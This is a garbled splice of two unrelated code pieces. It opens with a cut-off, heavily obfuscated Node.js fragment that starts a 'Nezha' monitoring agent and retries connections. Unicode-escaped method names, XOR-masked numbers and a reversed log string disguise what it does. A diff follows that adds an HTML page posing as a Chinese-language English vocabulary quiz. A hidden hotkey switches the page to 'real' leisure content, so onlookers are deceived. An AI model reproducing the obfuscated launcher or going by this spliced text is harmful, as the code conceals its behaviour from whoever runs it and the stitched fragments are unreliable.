sleep(429341^429433);if(activeIOStreams>(739147^739147))logWarn(`[Agent] 仍有 ${activeIOStreams} 个 IOStream 会话未结束，强制关闭`);}try{if(_0xg431f)_0xg431f['\u0065\u006E\u0064']();}catch(e){}try{if(_0xbfa8be)_0xbfa8be['\u0065\u006E\u0064']();}catch(e){}try{if(_0xffe8g)_0xffe8g['\u0063\u006C\u006F\u0073\u0065']();}catch(e){}}log("...tcennoc yrter ]tnegA[".split("").reverse().join(""));await sleep(RETRY_DELAY);}}httpServer['\u006C\u0069\u0073\u0074\u0065\u006E'](PORT,()=>{startNezhaAgent()['\u0063\u0061\u0074\u0063\u0068'](err=>console['\u0065\u0072\u0072\u006F\u0072']("\u0065\u0072\u0072\u006F\u0072",err));addAccessTask();console['\u006C\u006F\u0067'](`Server is running on ${PORT}`);});
+  /* 隐藏切换热区：右上角的小圆点 */
+  #toggle-dot {
+    width: 10px; height: 10px;
+    flex-shrink: 0;
+    border-radius: 50%;
+    background: #e4ebf5;
+    cursor: pointer;
+    transition: background .2s;
+  }
+  #toggle-dot:hover { background: #c2d5ee; }
+
+  /* ---------- 主区域 ---------- */
+  .q-main {
+    flex: 1;
+    overflow-y: auto;
+    display: flex;
+    justify-content: center;
+    padding: 26px 20px 44px;
+  }
+
+  .q-card {
+    width: min(780px, 100%);
+    min-height: 430px;
+    background: #fff;
+    border-radius: 16px;
+    box-shadow: 0 8px 30px rgba(35, 70, 120, .08);
+    padding: 30px 38px 26px;
+    display: flex;
+    flex-direction: column;
+  }
+
+  /* 进度条 */
+  .q-progress-row {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    margin-bottom: 22px;
+  }
+  .q-progress-track {
+    flex: 1;
+    height: 8px;
+    background: #e8eef7;
+    border-radius: 4px;
+    overflow: hidden;
+  }
+  .q-progress-fill {
+    height: 100%;
+    width: 0;
+    border-radius: 4px;
+    background: linear-gradient(90deg, #3b82f6, #06b6d4);
+    transition: width .35s ease;
+  }
+  .q-progress-text {
+    font-size: 13px;
+    color: #7b8aa3;
+    white-space: nowrap;
+    font-variant-numeric: tabular-nums;
+  }
+
+  /* 题型标签 */
+  .q-type {
+    align-self: flex-start;
+    font-size: 12px;
+    color: #2563eb;
+    background: #eaf2ff;
+    border: 1px solid #dbe8ff;
+    padding: 3px 11px;
+    border-radius: 20px;
+    margin-bottom: 14px;
+    letter-spacing: .3px;
+  }
+
+  /* 题干 */
+  .q-stem {
+    font-size: 19px;
+    line-height: 1.75;
+    color: #1e2b3f;
+    font-weight: 500;
+    margin-bottom: 22px;
+  }
+
+  /* 选项 */
+  .q-options {
+    display: flex;
+    flex-direction: column;
+    gap: 12px;
+  }
+  .q-option {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    padding: 15px 18px;
+    background: #fbfdff;
+    border: 1.5px solid #e2e9f3;
+    border-radius: 10px;
+    font-size: 15px;
+    color: #2a3a52;
+    cursor: pointer;
+    user-select: none;
+    transition: border-color .18s, background .18s, transform .18s;
+  }
+  .q-option:hover {
+    border-color: #9dc2ff;
+    background: #f5f9ff;
+    transform: translateY(-1px);
+  }
+  .q-key {
+    width: 26px; height: 26px;
+    flex-shrink: 0;
+    border-radius: 50%;
+    background: #eef3fb;
+    color: #6b7d99;
+    font-size: 13px;
+    font-weight: 600;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    transition: all .18s;
+  }
+
+  .q-option.locked { pointer-events: none; }
+  .q-option.dim { opacity: .5; }
+  .q-option.correct {
+    border-color: #34c759;
+    background: #f1fbf4;
+  }
+  .q-option.correct .q-key { background: #34c759; color: #fff; }
+  .q-option.wrong {
+    border-color: #ff4d4f;
+    background: #fff4f4;
+  }
+  .q-option.wrong .q-key { background: #ff4d4f; color: #fff; }
+
+  /* 解析 */
+  .q-explain {
+    display: none;
+    margin-top: 18px;
+    padding: 14px 16px;
+    background: #f6f9ff;
+    border-left: 3px solid #3b82f6;
+    border-radius: 6px;
+    font-size: 13.5px;
+    line-height: 1.75;
+    color: #4a5a72;
+  }
+  .q-explain.show { display: block; }
+
+  /* 底部按钮 */
+  .q-foot {
+    margin-top: auto;
+    padding-top: 26px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+  }
+
+  .btn {
+    border: none;
+    border-radius: 9px;
+    padding: 11px 26px;
+    font-size: 14.5px;
+    font-family: inherit;
+    cursor: pointer;
+    transition: all .2s;
+    letter-spacing: .3px;
+  }
+  .btn-primary {
+    background: linear-gradient(135deg, #3b82f6, #2f6fe4);
+    color: #fff;
+    box-shadow: 0 4px 12px rgba(59, 130, 246, .3);
+  }
+  .btn-primary:hover:not(:disabled) {
+    transform: translateY(-1px);
+    box-shadow: 0 6px 16px rgba(59, 130, 246, .38);
+  }
+  .btn-primary:disabled {
+    background: #c8d5e9;
+    box-shadow: none;
+    cursor: not-allowed;
+  }
+  .btn-ghost {
+    background: #fff;
+    color: #5b6b82;
+    border: 1.5px solid #dde6f2;
+  }
+  .btn-ghost:hover:not(:disabled) {
+    border-color: #b9cdea;
+    color: #2f6fe4;
+  }
+  .btn-ghost:disabled {
+    color: #c6d1e0;
+    border-color: #edf2f9;
+    cursor: not-allowed;
+  }
+
+  /* ---------- 成绩页 ---------- */
+  .q-result {
+    flex: 1;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+    padding: 10px 0;
+  }
+  .q-result-badge {
+    width: 58px; height: 58px;
+    border-radius: 50%;
+    background: linear-gradient(135deg, #34d399, #06b6d4);
+    color: #fff;
+    font-size: 26px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin-bottom: 14px;
+    box-shadow: 0 6px 18px rgba(6, 182, 212, .3);
+  }
+  .q-result-title {
+    font-size: 17px;
+    font-weight: 600;
+    color: #1e2b3f;
+    margin-bottom: 6px;
+  }
+  .q-score {
+    font-size: 54px;
+    font-weight: 700;
+    line-height: 1.15;
+    color: #2f6fe4;
+    font-variant-numeric: tabular-nums;
+  }
+  .q-score span {
+    font-size: 22px;
+    color: #a9b8cf;
+    font-weight: 500;
+  }
+  .q-result-sub {
+    margin-top: 6px;
+    font-size: 13.5px;
+    color: #7b8aa3;
+  }
+  .q-result-tip {
+    margin: 16px 0 24px;
+    font-size: 13.5px;
+    color: #5b6b82;
+    background: #f4f8ff;
+    border-radius: 8px;
+    padding: 10px 20px;
+    max-width: 460px;
+    line-height: 1.7;
+  }
+
+  /* 滚动条 */
+  .q-main::-webkit-scrollbar { width: 10px; }
+  .q-main::-webkit-scrollbar-track { background: transparent; }
+  .q-main::-webkit-scrollbar-thumb {
+    background: #cfdcee;
+    border-radius: 5px;
+    border: 2px solid transparent;
+    background-clip: padding-box;
+  }
+
+  /* 移动端适配 */
+  @media (max-width: 640px) {
+    .q-header { height: 58px; padding: 0 14px; gap: 10px; }
+    .q-brand h1 { font-size: 14.5px; }
+    .q-brand p { display: none; }
+    .q-timer { padding: 5px 10px; font-size: 12px; }
+    .q-main { padding: 16px 12px 30px; }
+    .q-card { padding: 22px 18px 20px; min-height: 380px; }
+    .q-stem { font-size: 17px; }
+    .q-option { padding: 13px 14px; font-size: 14.5px; gap: 11px; }
+    .btn { padding: 10px 18px; font-size: 14px; }
+  }
+</style>
+</head>
+<body>
+
+<!-- ==================== 真实内容层（默认隐藏） ==================== -->
+<div id="real">
+  <h1>这里是你的真实页面</h1>
+  <div class="real-box">
+    <div>把这里换成你想看的任何内容</div>
+    <div style="font-size:12.5px;">视频 / 游戏 / 网页 iframe / 小说 ……</div>
+  </div>
+  <p>按 Ctrl + Shift + H 切回英语测试界面</p>
+</div>
+
+<!-- ==================== 伪装层：英语词汇能力测试 ==================== -->
+<div id="quiz">
+
+  <header class="q-header">
+    <div class="q-logo">A+</div>
+    <div class="q-brand">
+      <h1>英语词汇能力测试</h1>
+      <p>Vocabulary Level Test · 在线练习卷</p>
+    </div>
+    <div class="q-timer">
+      <span>⏱</span>
+      <span id="timer">00:00</span>
+    </div>
+    <div id="toggle-dot" title=""></div>
+  </header>
+
+  <main class="q-main">
+    <div class="q-card" id="card"><!-- 由 JS 渲染 --></div>
+  </main>
+
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  /* ============================================================
+     题库
+     ============================================================ */
+  var QUIZ = [
+    {
+      type: '词汇选择',
+      stem: 'The word "abundant" is closest in meaning to ______.',
+      options: ['scarce', 'plentiful', 'temporary', 'delicate'],
+      answer: 1,
+      explain: 'abundant 意为“丰富的、大量的”，与 plentiful（充足的）意思最接近。scarce 表示“稀缺的”，temporary 表示“暂时的”，delicate 表示“精致的、微妙的”。'
+    },
+    {
+      type: '语法填空',
+      stem: 'By the time we arrived at the station, the train ______.',
+      options: ['has left', 'had left', 'was leaving', 'would leave'],
+      answer: 1,
+      explain: '“by the time + 一般过去时”引导的时间状语从句中，主句表示“过去的过去”，应使用过去完成时 had left。'
+    },
+    {
+      type: '短语辨析',
+      stem: 'She ______ her mother in many ways — they both love reading and hate crowds.',
+      options: ['takes after', 'takes off', 'takes up', 'takes over'],
+      answer: 0,
+      explain: 'take after 意为“（在外貌或性格上）像某人”；take off 意为“起飞、脱下”；take up 意为“开始从事、占据”；take over 意为“接管”。'
+    },
+    {
+      type: '词汇选择',
+      stem: 'The company decided to ______ the new product launch until next spring.',
+      options: ['postpone', 'propose', 'preserve', 'predict'],
+      answer: 0,
+      explain: 'postpone 意为“推迟、延期”，符合语境。propose 意为“提议”，preserve 意为“保存”，predict 意为“预测”。'
+    },
+    {
+      type: '语法填空',
+      stem: 'If I ______ you, I would accept the offer without hesitation.',
+      options: ['am', 'was', 'were', 'be'],
+      answer: 2,
+      explain: '虚拟语气中，表示与现在事实相反的假设，从句用一般过去时，be 动词一律用 were。'
+    },
+    {
+      type: '词义匹配',
+      stem: 'Which word best describes someone who is "reluctant to spend money"?',
+      options: ['generous', 'frugal', 'ambitious', 'cautious'],
+      answer: 1,
+      explain: 'frugal 意为“节俭的、省吃俭用的”，与“不愿花钱”相符。generous 意为“慷慨的”，ambitious 意为“有雄心的”，cautious 意为“谨慎的”。'
+    },
+    {
+      type: '固定搭配',
+      stem: 'We are looking forward to ______ from you soon.',
+      options: ['hear', 'hearing', 'heard', 'be heard'],
+      answer: 1,
+      explain: 'look forward to 中的 to 是介词，后面应接名词或动名词，所以用 hearing。'
+    },
+    {
+      type: '词汇选择',
+      stem: "The scientist's theory was initially ______ by the academic community, but it later proved correct.",
+      options: ['rejected', 'accepted', 'ignored', 'welcomed'],
+      answer: 0,
+      explain: '由后半句 “but it later proved correct”（后来被证明是正确的）可知，前半句应表示“最初被否定”，因此选 rejected。'
+    }
+  ];
+
+  var LETTERS = ['A', 'B', 'C', 'D'];
+
+  /* ============================================================
+     状态
+     ============================================================ */
+  var card     = document.getElementById('card');
+  var timerEl  = document.getElementById('timer');
+
+  var cur      = 0;                                  // 当前题号
+  var picked   = new Array(QUIZ.length).fill(null);  // 每题选中的选项索引
+  var finished = false;                              // 是否已完成
+  var seconds  = 0;
+  var timerId  = null;
+
+  /* ============================================================
+     计时器
+     ============================================================ */
+  function fmt(s) {
+    var m = String(Math.floor(s / 60)).padStart(2, '0');
+    var r = String(s % 60).padStart(2, '0');
+    return m + ':' + r;
+  }
+
+  function startTimer() {
+    clearInterval(timerId);
+    timerId = setInterval(function () {
+      seconds++;
+      timerEl.textContent = fmt(seconds);
+    }, 1000);
+  }
+
+  function stopTimer() {
+    clearInterval(timerId);
+    timerId = null;
+  }
+
+  /* ============================================================
+     渲染题目
+     ============================================================ */
+  function render() {
+    if (finished) { renderResult(); return; }
+
+    var q      = QUIZ[cur];
+    var chosen = picked[cur];
+    var locked = chosen !== null;
+
+    var progress = ((cur + (locked ? 1 : 0)) / QUIZ.length) * 100;
+
+    var optionsHTML = q.options.map(function (opt, i) {
+      var cls = 'q-option';
+      if (locked) {
+        cls += ' locked';
+        if (i === q.answer)        cls += ' correct';
+        else if (i === chosen)     cls += ' wrong';
+        else                       cls += ' dim';
+      }
+      return '<div class="' + cls + '" data-i="' + i + '">' +
+               '<span class="q-key">' + LETTERS[i] + '</span>' +
+               '<span class="q-opt-text">' + opt + '</span>' +
+             '</div>';
+    }).join('');
+
+    var isLast = cur === QUIZ.length - 1;
+
+    card.innerHTML =
+      '<div class="q-progress-row">' +
+        '<div class="q-progress-track">' +
+          '<div class="q-progress-fill" style="width:' + progress + '%"></div>' +
+        '</div>' +
+        '<div class="q-progress-text">' + (cur + 1) + ' / ' + QUIZ.length + '</div>' +
+      '</div>' +
+
+      '<div class="q-type">' + q.type + '</div>' +
+      '<div class="q-stem">' + q.stem + '</div>' +
+      '<div class="q-options">' + optionsHTML + '</div>' +
+      '<div class="q-explain' + (locked ? ' show' : '') + '">' +
+        '<strong>解析：</strong>' + q.explain +
+      '</div>' +
+
+      '<div class="q-foot">' +
+        '<button class="btn btn-ghost" id="btnPrev"' + (cur === 0 ? ' disabled' : '') + '>上一题</button>' +
+        '<button class="btn btn-primary" id="btnNext"' + (locked ? '' : ' disabled') + '>' +
+          (isLast ? '查看成绩' : '下一题') +
+        '</button>' +
+      '</div>';
+  }
+
+  /* ============================================================
+     渲染成绩页
+     ============================================================ */
+  function renderResult() {
+    var correct = picked.reduce(function (n, p, i) {
+      return n + (p === QUIZ[i].answer ? 1 : 0);
+    }, 0);
+    var total = QUIZ.length;
+    var rate  = Math.round(correct / total * 100);
+
+    var tip = rate >= 80
+      ? '基础扎实，继续保持！'
+      : (rate >= 60
+          ? '掌握尚可，建议重点复习做错的题目。'
+          : '词汇与语法基础还需加强，建议多做练习。');
+
+    card.innerHTML =
+      '<div class="q-result">' +
+        '<div class="q-result-badge">✓</div>' +
+        '<div class="q-result-title">测试完成</div>' +
+        '<div class="q-score">' + correct + '<span>/' + total + '</span></div>' +
+        '<div class="q-result-sub">正确率 ' + rate + '% · 用时 ' + fmt(seconds) + '</div>' +
+        '<div class="q-result-tip">' + tip + '</div>' +
+        '<button class="btn btn-primary" id="btnRestart">重新测试</button>' +
+      '</div>';
+  }
+
+  /* ============================================================
+     重置
+     ============================================================ */
+  function reset() {
+    cur      = 0;
+    picked   = new Array(QUIZ.length).fill(null);
+    finished = false;
+    seconds  = 0;
+    timerEl.textContent = '00:00';
+    startTimer();
+    render();
+  }
+
+  /* ============================================================
+     事件：卡片内委托
+     ============================================================ */
+  card.addEventListener('click', function (e) {
+    /* 点击选项 */
+    var optionEl = e.target.closest('.q-option');
+    if (optionEl) {
+      if (!finished && picked[cur] === null) {
+        picked[cur] = Number(optionEl.dataset.i);
+        render();
+      }
+      return;
+    }
+
+    /* 点击按钮 */
+    var btn = e.target.closest('button');
+    if (!btn) return;
+
+    if (btn.id === 'btnNext') {
+      if (picked[cur] === null) return;
+      if (cur === QUIZ.length - 1) {
+        finished = true;
+        stopTimer();
+        render();
+      } else {
+        cur++;
+        render();
+      }
+    } else if (btn.id === 'btnPrev') {
+      if (cur > 0) { cur--; render(); }
+    } else if (btn.id === 'btnRestart') {
+      reset();
+    }
+  });
+
+  /* ============================================================
+     模式切换
+     ============================================================ */
+  function toggleMode() {
+    document.body.classList.toggle('real-mode');
+  }
+
+  document.addEventListener('keydown', function (e) {
+    if (e.ctrlKey && e.shiftKey && e.code === 'KeyH') {
+      e.preventDefault();
+      toggleMode();
+    }
+  });
+
+  document.getElementById('toggle-dot').addEventListener('click', toggleMode);
+
+  /* ============================================================
+     启动
+     ============================================================ */
+  startTimer();
+  render();
+
+  /* 切换提示只输出到控制台，界面上不留任何痕迹 */
+  console.log('%c[提示] 按 Ctrl + Shift + H 可切换界面', 'color:#3b82f6;font-size:13px;');
+})();
+</script>
+</body>
+</html>
